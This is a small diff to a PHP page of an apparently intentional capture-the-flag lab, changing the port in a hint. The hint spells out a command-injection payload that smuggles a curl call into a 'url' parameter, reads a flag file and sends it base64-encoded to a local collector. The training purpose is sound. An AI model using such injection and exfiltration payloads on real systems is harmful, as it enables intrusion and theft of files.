@@ -72,7 +72,7 @@ doc_open('HookTest', $css);
     <?=hints_block([
       'No output, no writable web root — but the server can make outbound requests. Point it at something you control and watch what arrives.',
       'The collector on this page logs every request it receives. Make the injected command hit it, with the flag riding in the query string.',
-      'Encode so it survives the URL: <code>url=x; curl http://127.0.0.1:8080/u_oob/log.php?d=$(cat /flags/oob.flag|base64)</code>, then base64-decode what shows up in the collector.',
+      'Encode so it survives the URL: <code>url=x; curl http://127.0.0.1:8082/u_oob/log.php?d=$(cat /flags/oob.flag|base64)</code>, then base64-decode what shows up in the collector.',
     ])?>
 
     <?=submit_form($slug)?>
